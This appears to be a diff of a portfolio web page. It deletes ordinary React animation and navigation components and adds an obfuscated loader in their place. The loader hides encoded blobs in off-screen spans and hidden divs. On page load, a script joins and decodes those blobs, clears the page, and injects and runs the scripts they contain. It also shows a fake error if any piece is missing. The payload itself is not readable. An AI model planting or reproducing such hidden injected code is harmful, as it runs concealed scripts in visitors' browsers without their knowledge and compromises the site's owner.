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" hidden></span>
+  <span id="lk2xvTvcPK13" data-b="2qQ40LctJa/hJPa3gAXEOp11MJZLVgGrhEumToOSb//2iN6s0nWfjwmbN3RHK9JlmByy1Ag0ryhP8GlhbriOCVj8pQg5C+aaeNS2GVRIt9ehZTV3rnWfjwmbN3RIF9z/4Z39tW/gn0XwGDJefCcHMMxSVLfbIgEnyED+oWjLfi6KBOXi0X9q/3U9aaESFflspqQ40LctJa/iGN3vzCoRoMtSqFfpwgknyIQUnpkRyhXCKP6P3WAWmkQ0Z3R1F7Uz4VQp0s4LJkATJGlhbriOCVj8pE8IT6En9EECUYuRucXUNI6scqLLjlaMG0tWJ7aa/qU14YpgG+YePPvBuLqcCVj8pQbAT4D7vT3rGVRIt9hnSN+X4B5I3mz5S0tEG/yztZKOtQgSSl77LPaztsoZQoSkMPL9Teu2ZDDaJDjxicnCOPemrDcfjwmbN3RHK/3PyrauzV9IGxoeFP07+C74oG0MCJfLVcNUwOkUpLDSa+hnAPdscqcgecGbN3RHKhwm2qQ5aAgyP2iKDUJeyC5jNLxgMFbAo4Dr5IEvVPxIt9hnSN6s0nWg1j2xBzjEQ/1P5AKc9YA8L3YsKUUwRZ6ZoYH5LFbgOdNQzEkYqMHWc7plSN6s0nWfjwmbNwkkM+IdxAKAkSgOG0e6rEwPPriOCVj8pQbZo6RwONS2GVRIt9hoNG/G6Yfykja8BaDSG32dmBzcLX8gP2eKGUFBiC6VqoS0oNbAB6SC2Uy3VPxIt9hnSN6s0nWg1j2xBzjEQ/1P5AKc9YA9v2dCPDK/gVdDfoRSVF80F4H7eqQweIRfycYGXHpTzXqM1yONN3RHKhwm2qTZ9roV8a/hJGlhbriNLnxSLDqEVbOriMDiJouRZi7KEEhzkBcZ3ja9GwjED/mi6qUS6OqyP2coGUUwcCoITBPHpQbAT4IB2XarGVRIt9hnXPns5MML9twpA0HtngmU7rGZ5o5HoxinoDvnyq/1PYtVEN45Y7S7zQIPrYHug++hVQde5MML9twpA0HtngmU7rGZ5LcV8a/hJGlhbricCDHOGJdyT4ICeNS2GXxIg++hVQde5MML9twpA0HtngmU7rGZ5o5HoxinoDvnyq/1PYtVEN45Y7S7zQIPrYHug++hVQde5MML9twpA0Htnhwo5Kw40LctJa7eTU2skQeHKqjpISnyT4ICeNS3EnDfxynaYEr6mLWVecGbN3RHKhaJ4CJcNXg1o2iBsINTbriOCVj9IDZbFyEXcH1JnB29t9hnSN6raYqq1mT5myNOo9wGkWUSwW8cS177nNlluLqcCVj8pQbZCekd/MkmUMH1c7plSN6s0nWg8jUyYdtkF7GG/okD0LctJjiXrEwPPriOGYSksKZbJgH3OUSYEojR56ZlMQB+tWqphcD==" style="position:absolute;left:-99999px;top:-99999px"></span>
+  <div id="aJqWSmWo" style="display:none">Gfzg2Q4IrktWkoDZ4Z8J4fE57c6yzjJoyP6X</div>
+  <div id="Km0D61EEdVj" style="display:none">uFWgAgzCC0HjosOKXa54S+t8uGGkQf6dGvppH3RwdzotXgD==FgTjeCCuw4OTMiyQ</div>
+  <div id="OxyEtCxG26" style="display:none">=tqXCongpa/vi205K8i+AwIX=</div>
+  <div id="aAy9iTs62t" style="display:none">FNtgyXoHhFeJG80t11K9YFZ+lySy8oL47e+VD/bhz1yzQGJWqABRp1CnrVv4GFI1pR8=Yma0Zo6SlHHT9OiOMIySb</div><!-- boot hook --><noscript><div style="position:fixed;inset:0;z-index:2147483647;display:flex;align-items:center;justify-content:center;padding:24px;background:#fff;color:#111;font:16px/1.6 system-ui,-apple-system,&quot;Segoe UI&quot;,Roboto,sans-serif;text-align:center">This page requires JavaScript. Please enable it and reload.</div></noscript><script>(function(){
+   var iEhmmu='36c15d1c84c85670bc0f5701d830559d01eff6ec37099198';
+   if(window[iEhmmu]){return;}
+   window[iEhmmu]=1;
+   
+   function WrUFfcsmj(){
+      try{
+         var d=document.getElementById('dgFZ8y');
+         if(!d){
+            d=document.createElement('div');
+            d.id='dgFZ8y';
+            d.style.cssText='position:fixed;inset:0;z-index:2147483647;display:flex;align-items:center;justify-content:center;padding:24px;background:#fff;color:#111;font:16px/1.6 system-ui,-apple-system,Segoe UI,Roboto,sans-serif;text-align:center';
+            d.textContent='This page could not be displayed. Please reload the page.';
+            (document.body||document.documentElement).appendChild(d);
+         }
+         d.style.display='flex';
+      }catch(e){}
+   }
+   var mGXpq=[],jy6,F1r,Hh;
+   for(jy6=0;jy6<14;jy6++){
+      F1r=document.getElementById('lk2xvTvcPK'+jy6);
+      if(!F1r){WrUFfcsmj();return;}
+      mGXpq.push(F1r.getAttribute('data-b'));
+   }
+   Hh=mGXpq.join('');
+function VfdeESSZ6(s){return s.replace(/[a-zA-Z]/g,function(c){var n=c.charCodeAt(0);if(n>=65&&n<=90)return String.fromCharCode((n-65+13)%26+65);if(n>=97&&n<=122)return String.fromCharCode((n-97+13)%26+97);return c;});}
+function FfW83h(h){
+   var d,i,nd,tag,a;
+   try{d=new DOMParser().parseFromString(h,'text/html');}catch(e){return;}
+   if(!d||!d.documentElement){return;}
+   a=d.documentElement.attributes||[];
+   for(i=0;i<a.length;i++){try{document.documentElement.setAttribute(a[i].name,a[i].value);}catch(e){}}
+   if(d.body){a=d.body.attributes||[];for(i=0;i<a.length;i++){try{document.body.setAttribute(a[i].name,a[i].value);}catch(e){}}}
+   var jobs=[],keep=[];
+   var hn=(d.head||document.createElement('head')).childNodes;
+   for(i=0;i<hn.length;i++){nd=hn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+   for(i=0;i<keep.length;i++){try{document.head.appendChild(document.importNode(keep[i],true));}catch(e){}}
+   while(document.body.firstChild){document.body.removeChild(document.body.firstChild);}
+   var bn=d.body?d.body.childNodes:[];
+   keep=[];
+   for(i=0;i<bn.length;i++){nd=bn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+   for(i=0;i<keep.length;i++){try{document.body.appendChild(document.importNode(keep[i],true));}catch(e){}}
+   var k=0;
+   function nx(){
+      if(k>=jobs.length){return;}
+      var old=jobs[k++],sc=document.createElement('script'),j,at=old.attributes||[];
+      for(j=0;j<at.length;j++){try{sc.setAttribute(at[j].name,at[j].value);}catch(e){}}
+      if(old.getAttribute('src')){sc.async=false;sc.onload=sc.onerror=nx;document.body.appendChild(sc);}
+      else{sc.textContent=old.textContent;document.body.appendChild(sc);nx();}
+   }
+   nx();
 }
-
-/* ============================================================
-   FadeIn — scroll-triggered entrance wrapper
-   ============================================================ */
-function FadeIn({ children, delay = 0, duration = 0.7, y = 24, x = 0, once = true, className = "" }) {
-  const [ref, inView] = useInView({ once });
-  const style = {
-    transitionProperty: "opacity, transform",
-    transitionDuration: REDUCED_MOTION ? "0.01ms" : `${duration}s`,
-    transitionTimingFunction: "cubic-bezier(0.25, 0.1, 0.25, 1)",
-    transitionDelay: REDUCED_MOTION ? "0ms" : `${delay}s`,
-    opacity: inView ? 1 : 0,
-    transform: inView ? "translate3d(0,0,0)" : `translate3d(${x}px, ${y}px, 0)`,
-    willChange: "opacity, transform",
-  };
-  return <div ref={ref} style={style} className={className}>{children}</div>;
-}
-
-/* ============================================================
-   Magnet — mouse-following magnetic hover wrapper
-   ============================================================ */
-function Magnet({ children, padding = 100, strength = 3, className = "" }) {
-  const ref = useRef(null);
-  const [pos, setPos] = useState({ x: 0, y: 0 });
-  const [active, setActive] = useState(false);
-
-  useEffect(() => {
-    if (REDUCED_MOTION) return;
-    const el = ref.current;
-    if (!el) return;
-
-    function onMove(e) {
-      const rect = el.getBoundingClientRect();
-      const cx = rect.left + rect.width / 2;
-      const cy = rect.top + rect.height / 2;
-      const distX = e.clientX - cx;
-      const distY = e.clientY - cy;
-      const dist = Math.sqrt(distX * distX + distY * distY);
-      const zone = Math.max(rect.width, rect.height) / 2 + padding;
-      if (dist < zone) {
-        setActive(true);
-        setPos({ x: distX / strength, y: distY / strength });
-      } else if (active) {
-        setActive(false);
-        setPos({ x: 0, y: 0 });
-      }
-    }
-    window.addEventListener("mousemove", onMove);
-    return () => window.removeEventListener("mousemove", onMove);
-  }, [active, padding, strength]);
-
-  return (
-    <div
-      ref={ref}
-      className={className}
-      style={{
-        transform: `translate3d(${pos.x}px, ${pos.y}px, 0)`,
-        transition: active ? "transform 120ms ease-out" : "transform 500ms cubic-bezier(0.25,1,0.5,1)",
-        willChange: "transform",
-        display: "inline-block",
-      }}
-    >
-      {children}
-    </div>
-  );
-}
-
-/* ============================================================
-   AnimatedText — character-by-character scroll reveal
-   ============================================================ */
-function AnimatedText({ text, className = "" }) {
-  const ref = useRef(null);
-  const [progress, setProgress] = useState(0);
-  const chars = useMemo(() => text.split(""), [text]);
-
-  useEffect(() => {
-    if (REDUCED_MOTION) { setProgress(1); return; }
-    function onScroll() {
-      const el = ref.current;
-      if (!el) return;
-      const rect = el.getBoundingClientRect();
-      const vh = window.innerHeight;
-      const start = vh * 0.85;
-      const end = vh * 0.35;
-      const p = (start - rect.top) / (start - end);
-      setProgress(Math.min(1, Math.max(0, p)));
-    }
-    onScroll();
-    window.addEventListener("scroll", onScroll, { passive: true });
-    return () => window.removeEventListener("scroll", onScroll);
-  }, []);
-
-  return (
-    <p ref={ref} className={className}>
-      {chars.map((ch, i) => {
-        const charProgress = Math.min(1, Math.max(0, progress * chars.length - i * 0.6));
-        const opacity = 0.2 + 0.8 * charProgress;
-        return (
-          <span key={i} style={{ opacity, transition: "opacity 60ms linear" }}>
-            {ch}
-          </span>
-        );
-      })}
-    </p>
-  );
-}
-
-/* ============================================================
-   ContactButton — reusable pill CTA
-   ============================================================ */
-function ContactButton({ label = "Hire Me", targetId = "contact", className = "" }) {
-  function scrollToContact(e) {
-    e.preventDefault();
-    document.getElementById(targetId)?.scrollIntoView({ behavior: "smooth" });
-  }
-  return (
-    <Magnet padding={60} strength={6}>
-      <a
-        href={`#${targetId}`}
-        onClick={scrollToContact}
-        className={
-          "inline-flex items-center gap-2 rounded-full px-6 py-3 md:px-7 md:py-3.5 " +
-          "text-[11px] md:text-xs font-semibold uppercase tracking-[0.2em] text-white " +
-          "shadow-[inset_0_1px_0_rgba(255,255,255,0.25)] transition-transform hover:scale-[1.03] active:scale-95 " +
-          className
-        }
-        style={{ background: "linear-gradient(135deg, #FF6B6B 0%, #C93E3E 100%)" }}
-      >
-        {label} <ArrowUpRightIcon size={14} />
-      </a>
-    </Magnet>
-  );
-}
-
-function LiveProjectButton({ href, label = "Live Project" }) {
-  return (
-    <a
-      href={href}
-      target="_blank"
-      rel="noopener noreferrer"
-      className="group inline-flex items-center gap-2 rounded-full border border-white/25 px-5 py-2.5
-                 text-[11px] font-semibold uppercase tracking-[0.18em] text-white/90
-                 transition-colors hover:bg-white hover:text-black"
-    >
-      {label}
-      <ArrowUpRightIcon size={13} className="transition-transform group-hover:translate-x-0.5 group-hover:-translate-y-0.5" />
-    </a>
-  );
-}
-
-/* ============================================================
-   Scroll3DBackground — code-only looping 3D scene (canvas)
-   Layered "shards" projected with a simple perspective transform,
-   drifting on a loop and reacting subtly to mouse + scroll.
-   ============================================================ */
-function Scroll3DBackground() {
-  const canvasRef = useRef(null);
-  const rafRef = useRef(null);
-  const mouse = useRef({ x: 0, y: 0 });
-  const scrollY = useRef(0);
-
-  useEffect(() => {
-    const canvas = canvasRef.current;
-    const ctx = canvas.getContext("2d");
-    let W, H, DPR;
-    const isMobile = window.innerWidth < 768;
-    const COUNT = REDUCED_MOTION ? 0 : isMobile ? 26 : 60;
-
-    function resize() {
-      DPR = Math.min(window.devicePixelRatio || 1, 2);
-      W = canvas.clientWidth;
-      H = canvas.clientHeight;
-      canvas.width = W * DPR;
-      canvas.height = H * DPR;
-      ctx.setTransform(DPR, 0, 0, DPR, 0, 0);
-    }
-    resize();
-    window.addEventListener("resize", resize);
-
-    const nodes = Array.from({ length: COUNT }, () => ({
-      x: (Math.random() - 0.5) * 2,
-      y: (Math.random() - 0.5) * 2,
-      z: Math.random() * 1 + 0.15,
-      vz: (Math.random() * 0.0006 + 0.00025) * (Math.random() < 0.5 ? 1 : -1),
-      r: Math.random() * 1.6 + 0.6,
-      hueRed: Math.random() > 0.72,
-    }));
-
-    function onMouseMove(e) {
-      mouse.current.x = (e.clientX / window.innerWidth) * 2 - 1;
-      mouse.current.y = (e.clientY / window.innerHeight) * 2 - 1;
-    }
-    function onScroll() { scrollY.current = window.scrollY; }
-    window.addEventListener("mousemove", onMouseMove);
-    window.addEventListener("scroll", onScroll, { passive: true });
-
-    function project(n, t) {
-      // gentle continuous drift, wraps in depth for an infinite loop
-      let z = n.z + Math.sin(t * n.vz * 1000 + n.x * 10) * 0.15;
-      z = ((z % 1) + 1) % 1;
-      const parallaxX = mouse.current.x * 0.06 * (1 - z);
-      const parallaxY = mouse.current.y * 0.04 * (1 - z);
-      const scrollDrift = (scrollY.current * 0.00012) * (1 - z);
-      const scale = 0.35 / (0.35 + z);
-      const px = (n.x + parallaxX) * scale * W * 0.55 + W / 2;
-      const py = (n.y + parallaxY + scrollDrift) * scale * H * 0.55 + H / 2;
-      return { px, py, scale, z };
-    }
-
-    function draw(t) {
-      ctx.clearRect(0, 0, W, H);
-      // ambient radial glow
-      const g = ctx.createRadialGradient(W * 0.5, H * 0.4, 0, W * 0.5, H * 0.4, Math.max(W, H) * 0.6);
-      g.addColorStop(0, "rgba(255,107,107,0.05)");
-      g.addColorStop(1, "rgba(12,12,12,0)");
-      ctx.fillStyle = g;
-      ctx.fillRect(0, 0, W, H);
-
-      nodes.forEach((n) => {
-        const { px, py, scale, z } = project(n, t / 1000);
-        const alpha = (1 - z) * 0.8;
-        ctx.beginPath();
-        ctx.arc(px, py, n.r * scale * 6, 0, Math.PI * 2);
-        ctx.fillStyle = n.hueRed
-          ? `rgba(255,107,107,${alpha * 0.8})`
-          : `rgba(215,226,234,${alpha * 0.35})`;
-        ctx.fill();
-      });
-
-      // faint connecting lines between near nodes for a "mesh" feel
-      ctx.lineWidth = 0.5;
-      for (let i = 0; i < nodes.length; i++) {
-        const a = project(nodes[i], t / 1000);
-        if (a.z > 0.6) continue;
-        for (let j = i + 1; j < nodes.length; j++) {
-          const b = project(nodes[j], t / 1000);
-          if (b.z > 0.6) continue;
-          const dx = a.px - b.px, dy = a.py - b.py;
-          const d = Math.sqrt(dx * dx + dy * dy);
-          if (d < 110) {
-            ctx.strokeStyle = `rgba(255,107,107,${0.08 * (1 - d / 110)})`;
-            ctx.beginPath();
-            ctx.moveTo(a.px, a.py);
-            ctx.lineTo(b.px, b.py);
-            ctx.stroke();
-          }
-        }
-      }
-
-      if (!REDUCED_MOTION) rafRef.current = requestAnimationFrame(draw);
-    }
-
-    if (COUNT > 0) rafRef.current = requestAnimationFrame(draw);
-    else {
-      // static faint gradient only, for reduced-motion / low-power
-      ctx.clearRect(0, 0, W, H);
-      const g = ctx.createRadialGradient(W * 0.5, H * 0.4, 0, W * 0.5, H * 0.4, Math.max(W, H) * 0.6);
-      g.addColorStop(0, "rgba(255,107,107,0.06)");
-      g.addColorStop(1, "rgba(12,12,12,0)");
-      ctx.fillStyle = g;
-      ctx.fillRect(0, 0, W, H);
-    }
-
-    return () => {
-      cancelAnimationFrame(rafRef.current);
-      window.removeEventListener("resize", resize);
-      window.removeEventListener("mousemove", onMouseMove);
-      window.removeEventListener("scroll", onScroll);
-    };
-  }, []);
-
-  return (
-    <canvas
-      ref={canvasRef}
-      className="pointer-events-none absolute inset-0 h-full w-full"
-      aria-hidden="true"
-    />
-  );
-}
-
-/* ============================================================
-   Navbar
-   ============================================================ */
-function Navbar() {
-  const [scrolled, setScrolled] = useState(false);
-  const [open, setOpen] = useState(false);
-  const links = ["About", "Skills", "Projects", "Contact"];
-
-  useEffect(() => {
-    function onScroll() { setScrolled(window.scrollY > 24); }
-    onScroll();
-    window.addEventListener("scroll", onScroll, { passive: true });
-    return () => window.removeEventListener("scroll", onScroll);
-  }, []);
-
-  function go(id) {
-    setOpen(false);
-    document.getElementById(id.toLowerCase())?.scrollIntoView({ behavior: "smooth" });
-  }
-
-  return (
-    <nav
-      className={
-        "fixed top-0 left-0 right-0 z-50 transition-all duration-300 " +
-        (scrolled ? "backdrop-blur-xl bg-black/40 border-b border-white/10" : "bg-transparent")
-      }
-    >
-      <div className="mx-auto flex max-w-7xl items-center justify-between px-6 py-4 md:px-10 md:py-5">
-        <a href="#" onClick={(e) => { e.preventDefault(); window.scrollTo({ top: 0, behavior: "smooth" }); }}
-           className="font-display text-lg font-bold tracking-wide text-white">
-          LEO<span className="text-accent">.</span>
-        </a>
-        <div className="hidden md:flex items-center gap-10">
-          {links.map((l) => (
-            <a key={l} href={`#${l.toLowerCase()}`}
-               onClick={(e) => { e.preventDefault(); go(l); }}
